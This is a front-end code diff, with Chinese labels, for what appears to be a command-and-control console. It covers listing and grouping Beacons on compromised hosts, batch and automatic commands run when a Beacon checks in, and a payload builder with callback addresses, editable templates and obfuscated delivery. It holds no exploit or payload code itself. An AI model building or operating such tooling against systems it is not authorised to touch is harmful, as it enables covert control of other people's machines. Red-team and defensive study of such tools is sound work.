+            <span className="beacon-color-cell"><button type="button" className="beacon-color-swatch" style={{ backgroundColor: beaconColor(b.id) }} title="点击修改标记颜色" aria-label={`修改 ${b.hostname || b.id} 的标记颜色`} onClick={e => { e.stopPropagation(); setColorTarget(b) }} onKeyDown={e => e.stopPropagation()} onDragStart={e => e.stopPropagation()} /></span>
           </div>)}
           {!stashedBeacons.length && <div className="empty">收纳区为空</div>}
         </div>
       </div> : <div className="table">
-        <div className="tr th"><span>主机</span><span>Beacon ID</span><span>用户名</span><span>回连IP</span><span>平台</span><span>协议</span><span>心跳间隔</span><span>状态</span><span>首次上线</span><span>最后心跳</span><span>操作</span></div>
-        {visibleBeacons.map(b => <div className={`tr beac-row ${dragOverBeaconId === b.id ? 'drag-over' : ''}`} key={b.id} role="button" tabIndex={0} draggable onClick={() => openBeacon(b.id)} onKeyDown={e => e.key === 'Enter' && openBeacon(b.id)} onDragStart={e => { setDragBeaconId(b.id); e.dataTransfer.effectAllowed = 'move' }} onDragOver={e => { if (dragBeaconId) { e.preventDefault(); setDragOverBeaconId(b.id) } }} onDragLeave={() => setDragOverBeaconId('')} onDrop={e => { e.preventDefault(); if (dragBeaconId) reorderBeacon(dragBeaconId, b.id) }} onDragEnd={() => { setDragBeaconId(''); setDragOverBeaconId('') }}>
+        <div className="tr th"><span>主机</span><span>Beacon ID</span><span>用户名</span><span>回连IP</span><span>平台</span><span>权限</span><span>协议</span><span>心跳间隔</span><span>状态</span><span>首次上线</span><span>最后心跳</span><span>操作</span><span>标记</span></div>
+        {pagedVisibleBeacons.map(b => <div className={`tr beac-row ${dragOverBeaconId === b.id ? 'drag-over' : ''} ${activeBeaconId === b.id ? 'beacon-active' : ''}`} key={b.id} role="button" tabIndex={0} draggable onClick={() => openBeacon(b.id)} onKeyDown={e => e.key === 'Enter' && openBeacon(b.id)} onDragStart={e => { setDragBeaconId(b.id); e.dataTransfer.effectAllowed = 'move' }} onDragOver={e => { if (dragBeaconId) { e.preventDefault(); setDragOverBeaconId(b.id) } }} onDragLeave={() => setDragOverBeaconId('')} onDrop={e => { e.preventDefault(); if (dragBeaconId) reorderBeacon(dragBeaconId, b.id) }} onDragEnd={() => { setDragBeaconId(''); setDragOverBeaconId('') }}>
           <span className="host-cell"><span className="host-line"><span className="beacon-drag-handle" title="拖动调整显示顺序">⋮⋮</span><span>{b.hostname}</span></span>{b.note && <small>{b.note}</small>}</span>
-          <span className="mono beacon-id" title={b.id}>{b.id}</span><span>{b.username || '—'}</span><span className="mono">{b.remote_ip || b.client_ip || '—'}</span><span>{b.platform}</span><span>{b.protocol}</span>
+          <span className="mono beacon-id" title={b.id}>{b.id}</span><span>{b.username || '—'}</span><span className="mono">{b.remote_ip || b.client_ip || '—'}</span><span>{b.platform}</span><span><span className={`privilege-badge privilege-${beaconPrivilegeLevel(b)}`}>{beaconPrivilegeLabel(beaconPrivilegeLevel(b))}</span></span><span>{b.protocol}</span>
           <span className="mono">{b.heartbeat_interval != null ? `${Math.round(b.heartbeat_interval)}s` : '—'}</span>
           <span><Status status={b.status} /></span><span className="mono" title={b.first_seen || ''}>{b.first_seen?.slice(0,16) || '—'}</span><span className="mono" title={b.last_seen || ''}>{heartbeatAgo(b.last_seen)}</span>
-          <span className="row-actions"><button className="link" onClick={e => { e.stopPropagation(); openNote(b) }}>备注</button><button className="link" onClick={e => { e.stopPropagation(); setStash(b, true) }}>收纳</button></span>
+          <span className="row-actions"><BeaconIdCopyButton beaconId={b.id} /><button className="link" onClick={e => { e.stopPropagation(); openNote(b) }}>备注</button><button className="link" onClick={e => { e.stopPropagation(); setStash(b, true) }}>收纳</button></span>
+          <span className="beacon-color-cell"><button type="button" className="beacon-color-swatch" style={{ backgroundColor: beaconColor(b.id) }} title="点击修改标记颜色" aria-label={`修改 ${b.hostname || b.id} 的标记颜色`} onClick={e => { e.stopPropagation(); setColorTarget(b) }} onKeyDown={e => e.stopPropagation()} onDragStart={e => e.stopPropagation()} /></span>
         </div>)}
         {!visibleBeacons.length && <div className="empty">当前分组没有 Beacon。</div>}
       </div>}
+      <ListPagination
+        className="beacon-pagination"
+        unit="个"
+        currentPage={beaconCurrentPage}
+        pageCount={beaconPageCount}
+        pageSize={beaconPageSize}
+        onPageSizeChange={setBeaconPageSize}
+        pageInput={beaconPageInput}
+        onPageInputChange={setBeaconPageInput}
+        onJump={jumpBeaconPage}
+        onPageChange={setBeaconPage}
+        summary={<>{showStashed ? '收纳区' : (groupFilter !== 'all' ? '当前分组' : 'Beacon')} 第 <strong>{beaconCurrentPage}</strong> / {beaconPageCount} 页 · 共 {activeBeaconList.length} 个 · 本页 {pagedBeaconList.length} 个</>}
+      />
     </Panel>
 
-    <div className="beacon-admin-grid">
-      <Panel title="分组管理" eyebrow="BEACON GROUPS">
-        <div className="group-manager-inline">
-          <div className="group-sidebar">
-            <button className="primary" onClick={startNewGroup}>＋ 新建分组</button>
-            <div className="group-list">{groups.map(group => { const members = (group.beacon_ids || []).map(id => beacons.find(item => item.id === id)).filter(Boolean); const userNames = [...new Set(members.map(item => item.username).filter(Boolean))]; return <button key={group.id} className={`group-row ${selectedGroupId === group.id ? 'active' : ''}`} title={members.map(item => `${item.hostname} (${item.username || '—'})`).join('\n')} onClick={() => loadGroupEditor(group)}><strong>{group.name}</strong><small>{group.beacon_ids?.length || 0} Beacons · {(group.batch_tasks || group.auto_tasks || []).length} Batch</small>{userNames.length > 0 && <small className="group-users">用户：{userNames.join(', ')}</small>}</button> })}{!groups.length && <div className="empty">还没有分组</div>}</div>
+    <Panel title="分组管理" eyebrow="BEACON GROUPS" right={<span className="micro">{selectedGroupId ? `GROUP · ${groupBeaconIds.length}` : 'NEW GROUP'}</span>}>
+      <div className="group-management-full">
+        <div className="group-manager-top">
+          <div className="group-list group-list-horizontal">
+            {groups.map(group => {
+              const members = (group.beacon_ids || []).map(id => beacons.find(item => item.id === id)).filter(Boolean)
+              return <button key={group.id} className={`group-row ${selectedGroupId === group.id ? 'active' : ''}`} title={members.map(item => `${item.hostname} (${item.username || '—'})`).join('\n')} onClick={() => loadGroupEditor(group)}>
+                <strong>{group.name}</strong>
+                <small>{group.beacon_ids?.length || 0} Beacons · {(group.batch_tasks || group.auto_tasks || []).length} Batch</small>
+              </button>
+            })}
+            {!groups.length && <div className="empty">还没有分组，点击右侧“新建分组”。</div>}
           </div>
-          <div className="group-editor">
-            <label className="group-field">分组名称<input value={groupName} onChange={e => setGroupName(e.target.value)} placeholder="例如：生产区 / DMZ / 财务终端" /></label>
-            <div className="group-field"><span>加入分组的 Beacon</span><div className="group-beacon-picker">{beacons.filter(beacon => !beacon.stashed).map(beacon => <label key={beacon.id}><input type="checkbox" checked={groupBeaconIds.includes(beacon.id)} onChange={() => toggleGroupBeacon(beacon.id)} /><span className="group-beacon-label"><strong>{beacon.hostname}</strong><em>{beacon.note || '无备注'}</em></span><small>用户名：{beacon.username || '—'} · {beacon.platform} · {beacon.status}</small></label>)}</div>{groupBeaconIds.length > 0 && <div className="group-selected-beacons"><div className="eyebrow">CURRENT MEMBERS / 当前成员</div><div className="table group-member-table"><div className="tr th"><span>主机</span><span>Beacon ID</span><span>用户名</span><span>回连 IP</span><span>平台</span><span>状态</span></div>{groupBeaconIds.map(id => { const item = beacons.find(beacon => beacon.id === id); return item ? <div className="tr" key={id}><span>{item.hostname}</span><span className="mono beacon-id" title={item.id}>{item.id}</span><span><strong>{item.username || '—'}</strong></span><span className="mono">{item.remote_ip || item.client_ip || '—'}</span><span>{item.platform}</span><span><Status status={item.status} /></span></div> : null })}</div></div>}</div>
-            <label className="group-field">批量下发命令（每行一条）<textarea value={groupBatchText} onChange={e => setGroupBatchText(e.target.value)} placeholder={"pwd\nls /tmp\nwhoami"} /></label>
-            <div className="hint">分组只负责成员管理和手动批量下发；所有 Beacon 的自动命令在右侧统一设置。</div>
-            {groupMsg && <div className="banner info">{groupMsg}</div>}
-            <div className="modal-actions"><button className="ghost danger" onClick={deleteGroup} disabled={!selectedGroupId}>删除分组</button><button className="ghost" onClick={batchDispatchGroup} disabled={!selectedGroupId}>批量下发</button><button className="primary" onClick={saveGroup}>保存分组</button></div>
+          <div className="quick-buttons group-manager-actions">
+            <button className="primary" onClick={startNewGroup}>＋ 新建分组</button>
+            <button className="ghost danger" onClick={deleteGroup} disabled={!selectedGroupId}>删除分组</button>
+            <button className="ghost" onClick={batchDispatchGroup} disabled={!selectedGroupId}>批量下发</button>
+            <button className="primary" onClick={saveGroup}>保存分组</button>
           </div>
         </div>
-      </Panel>
+        <div className="group-manager-fields">
+          <label className="group-field">分组名称<input value={groupName} onChange={e => setGroupName(e.target.value)} placeholder="例如：生产区 / DMZ / 财务终端" /></label>
+          <label className="group-field group-default-field">新上线 Beacon 自动加入
+            <select value={defaultGroupId} onChange={e => saveDefaultGroup(e.target.value)}>
+              <option value="">不自动分组</option>
+              {groups.map(group => <option key={group.id} value={group.id}>{group.name}</option>)}
+            </select>
+          </label>
+          <div className="hint">左侧为候选 Beacon，右侧为当前分组成员；两侧都支持主机名、用户名、平台、权限、状态、颜色筛选，以及每页条数、页码按钮和输入跳页。新上线自动分组只对首次出现的 Beacon 生效，之后手动移出分组不会被重复加入；分组只负责成员管理和手动批量下发，全舰队自动命令及其筛选条件在下方配置。</div>
+        </div>
+        <div className="group-dual-grid">
+          <BeaconDualList side="candidate" title="候选 Beacon" items={groupCandidateBeacons} selectedIds={groupBeaconIds} colorFor={beaconColor} onAdd={toggleGroupBeacon} onSetColor={setColorTarget} />
+          <BeaconDualList side="member" title="当前成员" items={groupMemberBeacons} selectedIds={groupBeaconIds} colorFor={beaconColor} onRemove={toggleGroupBeacon} onSetColor={setColorTarget} />
+        </div>
+        <label className="group-field group-batch-field">批量下发命令（每行一条）<textarea value={groupBatchText} onChange={e => setGroupBatchText(e.target.value)} placeholder={"pwd\nls /tmp\nwhoami"} /></label>
+        {groupMsg && <div className="banner info">{groupMsg}</div>}
+      </div>
+    </Panel>
 
-      <Panel title="自动命令管理" eyebrow="GLOBAL AUTO / ALL BEACONS" right={<span className="micro">ALL BEACONS</span>}>
-        <div className="global-auto-editor">
-          <div className="hint">默认对所有 Beacon 生效，不看分组。任何 Beacon 重新上线时都会按这里的顺序串行执行。</div>
-          <div className="global-auto-list">
-            {globalRows.map((row, index) => <div className={`global-auto-row ${dragIndex === index ? 'dragging' : ''}`} key={`global-${index}`} draggable onDragStart={() => setDragIndex(index)} onDragEnd={() => setDragIndex(-1)} onDragOver={e => e.preventDefault()} onDrop={() => { moveGlobalRow(dragIndex, index); setDragIndex(-1) }}>
+    <div className="file-section-gap" />
+
+    <Panel title="自动命令管理" eyebrow="GLOBAL AUTO / FILTERED BEACONS" right={<div className="quick-buttons"><span className="micro">{globalRowsDirty ? 'UNSAVED' : 'CONDITIONAL AUTO'}</span></div>}>
+      <div className="global-auto-editor">
+        <div className="hint">全舰队自动命令在 Beacon 重新上线时按顺序串行执行；每条命令只在匹配其筛选条件时执行。可组合平台、权限、用户名、主机名和协议条件，选择“全部”或留空表示不限制。用户名和主机名支持逗号分隔及 * 通配符。</div>
+        <div className="global-auto-list">
+          {globalRows.map((row, index) => <div className={`global-auto-item ${dragIndex === index ? 'dragging' : ''}`} key={`global-${index}`} draggable onDragStart={() => setDragIndex(index)} onDragEnd={() => setDragIndex(-1)} onDragOver={e => e.preventDefault()} onDrop={() => { moveGlobalRow(dragIndex, index); setDragIndex(-1) }}>
+            <div className="global-auto-row">
               <span className="drag-handle" title="上下拖动排序">⋮⋮</span>
-              <input value={row} onChange={e => updateGlobalRow(index, e.target.value)} placeholder="例如：pwd、ls /tmp、exec id" />
+              <input value={row.command || ''} onChange={e => updateGlobalRow(index, e.target.value)} placeholder="例如：pwd、ls /tmp、exec id" />
               <button className="ghost" onClick={() => moveGlobalRow(index, Math.max(0, index - 1))} disabled={index === 0}>↑</button>
               <button className="ghost" onClick={() => moveGlobalRow(index, Math.min(globalRows.length - 1, index + 1))} disabled={index === globalRows.length - 1}>↓</button>
               <button className="ghost danger" onClick={() => removeGlobalRow(index)}>×</button>
-            </div>)}
-            {!globalRows.length && <div className="empty">还没有全舰队自动命令</div>}
-          </div>
-          <div className="modal-actions"><button className="ghost" onClick={addGlobalRow}>＋ 添加命令</button><button className="primary" onClick={saveGlobalAuto}>保存自动命令</button></div>
-          {globalMsg && <div className="banner info">{globalMsg}</div>}
+            </div>
+            <div className="global-auto-filters">
+              <label>平台<select value={row.filters?.platform || 'all'} onChange={e => updateGlobalFilter(index, 'platform', e.target.value)}><option value="all">全部平台</option><option value="linux">Linux</option><option value="windows">Windows</option></select></label>
+              <label>权限<select value={row.filters?.privilege || 'all'} onChange={e => updateGlobalFilter(index, 'privilege', e.target.value)}>{AUTO_PRIVILEGE_OPTIONS.map(([value, label]) => <option key={value} value={value}>{label}</option>)}</select></label>
+              <label>用户名<input value={row.filters?.username || ''} onChange={e => updateGlobalFilter(index, 'username', e.target.value)} placeholder="root, admin*" /></label>
+              <label>主机名<input value={row.filters?.hostname || ''} onChange={e => updateGlobalFilter(index, 'hostname', e.target.value)} placeholder="web-*, db-01" /></label>
+              <label>协议<select value={row.filters?.protocol || 'all'} onChange={e => updateGlobalFilter(index, 'protocol', e.target.value)}><option value="all">全部协议</option><option value="tcp">tcp</option><option value="udp">udp</option><option value="http">http</option><option value="https">https</option><option value="dns">dns</option></select></label>
+            </div>
+          </div>)}
+          {!globalRows.length && <div className="empty">还没有全舰队自动命令</div>}
         </div>
-      </Panel>
-    </div>
+        <div className="modal-actions"><button className="ghost" onClick={addGlobalRow}>＋ 添加命令</button><button className="primary" onClick={saveGlobalAuto}>保存自动命令</button></div>
+        {globalMsg && <div className="banner info">{globalMsg}</div>}
+      </div>
+    </Panel>
 
+    {colorTarget && <div className="modal-back" onClick={() => setColorTarget(null)}><div className="modal beacon-color-modal" onClick={e => e.stopPropagation()}>
+      <div className="modal-head"><div><div className="eyebrow">BEACON MARKER COLOR</div><h2>标记颜色</h2><p className="micro">{colorTarget.hostname || colorTarget.id} · {colorTarget.id}</p></div><button className="ghost" onClick={() => setColorTarget(null)}>关闭</button></div>
+      <div className="beacon-color-body">
+        <div className="beacon-color-current"><span style={{ backgroundColor: beaconColor(colorTarget.id) }} /><div><small>当前颜色</small><code>{beaconColor(colorTarget.id)}</code></div></div>
+        <div className="beacon-color-grid">{BEACON_MARKER_COLORS.map(item => <button type="button" key={item.value} className={`beacon-color-choice ${String(beaconColor(colorTarget.id)).toLowerCase() === item.value.toLowerCase() ? 'active' : ''}`} style={{ backgroundColor: item.value }} title={item.name} aria-label={item.name} onClick={() => setBeaconColor(colorTarget.id, item.value)} />)}</div>
+        <div className="beacon-color-custom"><span>自定义颜色</span><input type="color" value={beaconColor(colorTarget.id)} onChange={e => setBeaconColor(colorTarget.id, e.target.value)} aria-label="自定义标记颜色" /><code>{beaconColor(colorTarget.id)}</code></div>
+        <div className="hint">颜色保存在当前浏览器。进入 Beacon 后列表行会变为黄色，返回列表仍保持黄色，直到你进入另一个 Beacon；此时上一个 Beacon 会恢复成它原本的标记颜色。</div>
+      </div>
+      <div className="modal-actions"><button className="ghost" onClick={() => resetBeaconColor(colorTarget.id)}>恢复默认灰色</button><button className="primary" onClick={() => setColorTarget(null)}>完成</button></div>
+    </div></div>}
     {noteTarget && <div className="modal-back"><div className="modal beacon-note-modal"><div className="modal-head"><div><div className="eyebrow">BEACON NOTE</div><h2>{noteTarget.hostname}</h2><p className="micro">{noteTarget.id}</p></div><button className="ghost" onClick={() => setNoteTarget(null)}>关闭</button></div><div className="note-modal-body">{noteError && <div className="banner error">{noteError}</div>}<textarea value={noteText} onChange={e => setNoteText(e.target.value)} placeholder="记录这个 Beacon 是什么主机、什么业务、什么用途、注意事项……" autoFocus /></div><div className="modal-actions"><button className="ghost" onClick={() => setNoteTarget(null)}>取消</button><button className="primary" onClick={saveNote} disabled={noteBusy}>{noteBusy ? '保存中…' : '保存备注'}</button></div></div></div>}
   </div>
 }
@@ -1232,17 +1112,29 @@ function Onboarding({ embedded = false }) {
 }
 
 function Payloads({ listeners, embedded = false }) {
+  const paneActive = usePaneActive()
   const [listenerId, setListenerId] = useState(listeners[0]?.id || '')
   const [payloadType, setPayloadType] = useState('registration')
   const [maxInstances, setMaxInstances] = useState(3)
   const [name, setName] = useState('注册载荷')
   const [ttlSeconds, setTtlSeconds] = useState(0)
   const [connectHost, setConnectHost] = useState('')
+  const [connectPort, setConnectPort] = useState('')
+  const [publicBase, setPublicBase] = useState('')
+  const [templates, setTemplates] = useState([])
+  const [templateId, setTemplateId] = useState('')
+  const [templateEditorOpen, setTemplateEditorOpen] = useState(false)
+  const [templateDetail, setTemplateDetail] = useState(null)
+  const [templateSection, setTemplateSection] = useState('runtime_template')
+  const [templateDraft, setTemplateDraft] = useState('')
+  const [templateBusy, setTemplateBusy] = useState('')
+  const [templateMsg, setTemplateMsg] = useState('')
+  const [templateMsgTone, setTemplateMsgTone] = useState('')
   const [opts, setOpts] = useState({ fast_interval: 5, slow_interval: 30, finish_delay: 5, jitter: 0.2, max_concurrent_tasks: 8, fallback_after_seconds: 300 })
   const [generated, setGenerated] = useState(null)
   const [activePayloads, setActivePayloads] = useState([])
   const [payloadPage, setPayloadPage] = useState(1)
-  const [payloadPageSize, setPayloadPageSize] = useState(10)
+  const [payloadPageSize, setPayloadPageSize] = useState(DEFAULT_LIST_PAGE_SIZE)
   const [payloadPageInput, setPayloadPageInput] = useState('1')
   const [lifecycleTtl, setLifecycleTtl] = useState(900)
   const [obfBusy, setObfBusy] = useState('')
@@ -1255,27 +1147,25 @@ function Payloads({ listeners, embedded = false }) {
   const loadActive = useCallback(async () => {
     try { setActivePayloads(await action('payload.list') || []) } catch { /* keep previous list on transient errors */ }
   }, [])
+  const loadTemplates = useCallback(async () => {
+    try {
+      const list = await action('payload.template.list') || []
+      setTemplates(list)
+      setTemplateId(prev => (prev && list.some(item => item.id === prev)) ? prev : (list[0]?.id || ''))
+    } catch { /* template list falls back to server default */ }
+  }, [])
   useEffect(() => {
+    if (!paneActive) return undefined
     loadDataPlane()
     loadActive()
+    loadTemplates()
     const id = setInterval(() => { if (isDocumentVisible()) { loadDataPlane(); loadActive() } }, 8000)
     return () => clearInterval(id)
-  }, [loadDataPlane, loadActive])
+  }, [paneActive, loadDataPlane, loadActive, loadTemplates])
   useEffect(() => { if (!listenerId && listeners[0]) setListenerId(listeners[0].id) }, [listeners, listenerId])
   const payloadPageCount = Math.max(1, Math.ceil(activePayloads.length / payloadPageSize))
   const payloadCurrentPage = Math.min(Math.max(1, payloadPage), payloadPageCount)
   const pagedActivePayloads = activePayloads.slice((payloadCurrentPage - 1) * payloadPageSize, payloadCurrentPage * payloadPageSize)
-  const payloadPageItems = useMemo(() => {
-    if (payloadPageCount <= 7) return Array.from({ length: payloadPageCount }, (_, index) => ({ type: 'page', page: index + 1, key: `pp-${index + 1}` }))
-    const wanted = new Set([1, payloadPageCount, payloadCurrentPage - 2, payloadCurrentPage - 1, payloadCurrentPage, payloadCurrentPage + 1, payloadCurrentPage + 2])
-    const pages = [...wanted].filter(page => page >= 1 && page <= payloadPageCount).sort((a, b) => a - b)
-    const items = []
-    pages.forEach((page, index) => {
-      if (index > 0 && page - pages[index - 1] > 1) items.push({ type: 'gap', key: `pgap-${page}` })
-      items.push({ type: 'page', page, key: `pp-${page}` })
-    })
-    return items
-  }, [payloadPageCount, payloadCurrentPage])
   const jumpPayloadPage = (value) => {
     const parsed = Math.floor(Number(value))
     if (!Number.isFinite(parsed)) return
@@ -1295,7 +1185,16 @@ function Payloads({ listeners, embedded = false }) {
     if (dataPlane.status !== 'listening') { setMsg('数据面监听服务未开启，请先在文件管理最下方开启监听'); return }
     setLifecycleBusy('generate'); setMsg('')
     try {
-      const base = { name, ttl_seconds: Number(ttlSeconds || 0), public_host: connectHost.trim(), public_url: dataPlane.public_url || `http://${window.location.hostname}:${dataPlane.port || 61325}`, ...opts }
+      const effectivePublicUrl = publicBase.trim() || dataPlane.public_url || `http://${window.location.hostname}:${dataPlane.port || 61325}`
+      const base = {
+        name,
+        ttl_seconds: Number(ttlSeconds || 0),
+        public_host: connectHost.trim(),
+        public_port: connectPort.trim(),
+        public_url: effectivePublicUrl,
+        template_id: templateId,
+        ...opts,
+      }
       let p
       if (payloadType === 'registration') p = await action('payload.generate_registration', { ...base, listener_id: listenerId, max_instances: Number(maxInstances || 3) })
       else p = await action('payload.generate_onetime', { ...base, listener_id: listenerId })
@@ -1351,15 +1250,104 @@ function Payloads({ listeners, embedded = false }) {
       setMsg('载荷已撤销，关联载荷/部署/下载记录已同步失效。')
     } catch (err) { setMsg(err.message) } finally { setLifecycleBusy('') }
   }
+  const handleTemplateEditorChange = useCallback((value) => {
+    setTemplateDraft(value)
+    setTemplateDetail(prev => prev ? { ...prev, [templateSection]: value } : prev)
+  }, [templateSection])
+  const templateSections = [
+    { key: 'runtime_template', label: '载荷运行模板（阶段二）' },
+    { key: 'bootstrap_template', label: '注册引导模板' },
+    { key: 'onetime_template', label: '一次性引导模板' },
+    { key: 'task_prelude', label: '任务下发兼容头' },
+  ]
+  const openTemplateEditor = async (targetId = templateId) => {
+    if (!targetId) { setMsg('请先选择载荷生成模板'); return }
+    setTemplateBusy('load'); setTemplateMsg(''); setTemplateMsgTone('')
+    try {
+      const detail = await action('payload.template.get', { template_id: targetId })
+      setTemplateDetail(detail)
+      setTemplateSection('runtime_template')
+      setTemplateDraft(detail.runtime_template || '')
+      setTemplateEditorOpen(true)
+    } catch (err) { setMsg(err.message) } finally { setTemplateBusy('') }
+  }
+  const changeTemplateSection = (section) => {
+    if (!templateDetail) return
+    const nextDetail = { ...templateDetail, [templateSection]: templateDraft }
+    setTemplateDetail(nextDetail)
+    setTemplateSection(section)
+    setTemplateDraft(nextDetail[section] || '')
+    setTemplateMsg(''); setTemplateMsgTone('')
+  }
+  const saveTemplate = async () => {
+    if (!templateDetail || templateBusy) return
+    setTemplateBusy('save'); setTemplateMsg(''); setTemplateMsgTone('')
+    try {
+      const patch = { [templateSection]: templateDraft }
+      const updated = await action('payload.template.save', { template_id: templateDetail.id, ...patch })
+      setTemplateDetail(updated)
+      setTemplateDraft(updated[templateSection] || '')
+      setTemplateMsgTone('success')
+      setTemplateMsg('模板已保存；之后生成并绑定该模板的 Beacon 会使用此版本下发源和任务兼容代码。')
+      await loadTemplates()
+    } catch (err) { setTemplateMsgTone('error'); setTemplateMsg(err.message) } finally { setTemplateBusy('') }
+  }
+  const resetTemplatePreset = async (targetId = templateId, fromModal = false) => {
+    if (!targetId || templateBusy) return
+    if (typeof window !== 'undefined' && !window.confirm('确认还原为预设模板？当前模板的编辑内容将被覆盖。')) return
+    setTemplateBusy('reset'); setTemplateMsg(''); setTemplateMsgTone('')
+    try {
+      const updated = await action('payload.template.reset', { template_id: targetId })
+      await loadTemplates()
+      if (fromModal) {
+        setTemplateDetail(updated)
+        setTemplateDraft(updated[templateSection] || '')
+        setTemplateMsgTone('success'); setTemplateMsg('已还原为内置预设模板。')
+      } else {
+        setMsg(`模板「${updated.name}」已还原为预设内容。`)
+      }
+    } catch (err) {
+      if (fromModal) { setTemplateMsgTone('error'); setTemplateMsg(err.message) } else { setMsg(err.message) }
+    } finally { setTemplateBusy('') }
+  }
+  const copyTemplate = async () => {
+    if (!templateDetail || templateBusy) return
+    const copyName = typeof window !== 'undefined' ? window.prompt('自定义模板名称', `${templateDetail.name} 副本`) : ''
+    if (!copyName || !copyName.trim()) return
+    setTemplateBusy('copy'); setTemplateMsg(''); setTemplateMsgTone('')
+    try {
+      const current = { ...templateDetail, [templateSection]: templateDraft }
+      const created = await action('payload.template.create', { name: copyName.trim(), base_id: templateDetail.id, profile: templateDetail.profile })
+      const saved = await action('payload.template.save', {
+        template_id: created.id,
+        runtime_template: current.runtime_template || '',
+        bootstrap_template: current.bootstrap_template || '',
+        onetime_template: current.onetime_template || '',
+        task_prelude: current.task_prelude || '',
+      })
+      setTemplateDetail(saved); setTemplateDraft(saved[templateSection] || ''); setTemplateId(saved.id)
+      setTemplateMsgTone('success'); setTemplateMsg('已保存为自定义模板并选中，可在生成载荷时直接使用。')
+      await loadTemplates()
+    } catch (err) { setTemplateMsgTone('error'); setTemplateMsg(err.message) } finally { setTemplateBusy('') }
+  }
   const body = <><div className="two-col narrow-left">
     <Panel title="生成载荷" eyebrow="BUILD">
       <form className="form" onSubmit={generate}>
         <label>载荷类型<select value={payloadType} onChange={e => chooseType(e.target.value)}><option value="registration">注册载荷（动态身份）</option><option value="onetime">一次性载荷（固定身份、单实例保活）</option></select></label>
         <label>正式载荷监听器<select value={listenerId} onChange={e => setListenerId(e.target.value)}>{listeners.map(l => <option value={l.id} key={l.id}>{l.protocol} / {l.public_host}:{l.port}</option>)}</select></label>
+        <label>载荷生成模板<select value={templateId} onChange={e => setTemplateId(e.target.value)}>{templates.map(t => <option value={t.id} key={t.id}>{t.name} · {t.profile_label}{t.customized ? ' · 已自定义' : ''}</option>)}</select></label>
+        <div className="payload-template-row">
+          <button type="button" className="ghost" onClick={() => openTemplateEditor(templateId)} disabled={!!templateBusy}>{templateBusy === 'load' ? '载入中…' : '查看 / 编辑模板'}</button>
+          <button type="button" className="ghost" onClick={() => resetTemplatePreset(templateId, false)} disabled={!!templateBusy || !templateId}>还原预设模板</button>
+          <span className="hint">模板决定载荷源码和 Beacon 回连后的任务下发语法；可先编辑修正模板 Bug，再生成载荷。</span>
+        </div>
         {payloadType === 'registration' && <><label>最多注册实例数<input type="number" min="1" max="4294967295" value={maxInstances} onChange={e => setMaxInstances(e.target.value)} /></label><div className="hint">填写 1 到 4294967295 的正整数，不再提供无限注册选项。</div></>}
         <label>名称<input value={name} onChange={e => setName(e.target.value)} /></label>
         <label>Payload 有效期(秒，0=无限)<input type="number" min="0" value={ttlSeconds} onChange={e => setTtlSeconds(e.target.value)} /></label>
-        <label>回连 IP / 域名（可选，留空使用监听器地址）<input value={connectHost} onChange={e => setConnectHost(e.target.value)} placeholder="例如 192.168.1.10 或 c2.example.com" /></label>
+        <label>回连地址（IP / 域名 / URL，可带端口；留空使用监听器）<input value={connectHost} onChange={e => setConnectHost(e.target.value)} placeholder="例如 192.168.1.10:8080、c2.example.com:443 或 http://192.168.1.10:8080/custom/poll" /></label>
+        <label>回连端口（可选，留空使用监听器或地址内端口）<input type="number" min="1" max="65535" value={connectPort} onChange={e => setConnectPort(e.target.value)} placeholder="例如 8080" /></label>
+        <label>载荷数据面下载 URL（可选，支持端口；留空使用数据面地址）<input value={publicBase} onChange={e => setPublicBase(e.target.value)} placeholder={dataPlane.public_url || 'http://192.168.1.10:61325'} /></label>
+        <div className="hint">回连地址支持 <code>192.168.1.10:8080</code>、<code>[IPv6]:端口</code> 以及完整 URL。填写 URL 时会同时覆盖协议、主机、端口和 HTTP 路径，例如 <code>http://192.168.1.10:8080/agent/poll</code>；即使与监听器配置不同，也会按此目标生成 Beacon。</div>
         <div className="payload-options">
           <label>快速回连(s)<input type="number" step="0.5" value={opts.fast_interval} onChange={e => setOpts({ ...opts, fast_interval: e.target.value })} /></label>
           <label>缓慢回连(s)<input type="number" step="1" value={opts.slow_interval} onChange={e => setOpts({ ...opts, slow_interval: e.target.value })} title="空闲时的最大回连间隔，也决定任务最长等待时间" /></label>
@@ -1374,7 +1362,7 @@ function Payloads({ listeners, embedded = false }) {
     </Panel>
     <Panel title={generated ? generated.name : '投递方式'} eyebrow="DELIVERY">
       {!generated ? <div className="empty">生成载荷或点击下方活动载荷后可在此查看投递命令、轮换、更新 TTL 与撤销。</div> : <div className="delivery">
-        <div className="meta-grid"><div><span>Payload ID</span><code>{generated.id}</code></div><div><span>Beacon</span><code>{generated.beacon_id || '—'}</code></div><div><span>协议</span><strong>{generated.protocol}</strong></div><div><span>过期时间</span><strong>{formatExpiry(generated.expires_at)}</strong></div><div><span>大小</span><strong>{generated.size} B</strong></div><div><span>混淆状态</span><strong>已混淆 {Object.values(generated.obfuscated_methods || {}).filter(Boolean).length}/3 种投递</strong></div><div><span>下载</span><a className="link" href={generated.download_url}>payload.py</a></div><div><span>快端 / 慢端</span><strong>{generated.settings?.fast_interval}s / {generated.settings?.slow_interval}s</strong></div><div><span>抖动 / 聚合</span><strong>{generated.settings?.jitter} / {generated.settings?.finish_delay}s</strong></div><div><span>最大并发</span><strong>{generated.settings?.max_concurrent_tasks}</strong></div></div>
+        <div className="meta-grid"><div><span>Payload ID</span><code>{generated.id}</code></div><div><span>Beacon</span><code>{generated.beacon_id || '—'}</code></div><div><span>协议</span><strong>{generated.protocol}</strong></div><div><span>回连目标</span><strong>{generated.callback_target || `${generated.host || '—'}:${generated.port || '—'}`}</strong></div><div><span>Python 模板</span><strong>{generated.python_template_name || generated.python_template_id || '最新 Python 3 模板'}{generated.python_profile ? ` (${generated.python_profile})` : ''}</strong></div><div><span>过期时间</span><strong>{formatExpiry(generated.expires_at)}</strong></div><div><span>大小</span><strong>{generated.size} B</strong></div><div><span>混淆状态</span><strong>已混淆 {Object.values(generated.obfuscated_methods || {}).filter(Boolean).length}/3 种投递</strong></div><div><span>下载</span><a className="link" href={generated.download_url}>payload.py</a></div><div><span>快端 / 慢端</span><strong>{generated.settings?.fast_interval}s / {generated.settings?.slow_interval}s</strong></div><div><span>抖动 / 聚合</span><strong>{generated.settings?.jitter} / {generated.settings?.finish_delay}s</strong></div><div><span>最大并发</span><strong>{generated.settings?.max_concurrent_tasks}</strong></div></div>
         <div className="form payload-lifecycle-row">
           <label>新 TTL(秒，0=无限)<input type="number" min="0" value={lifecycleTtl} onChange={e => setLifecycleTtl(e.target.value)} /></label>
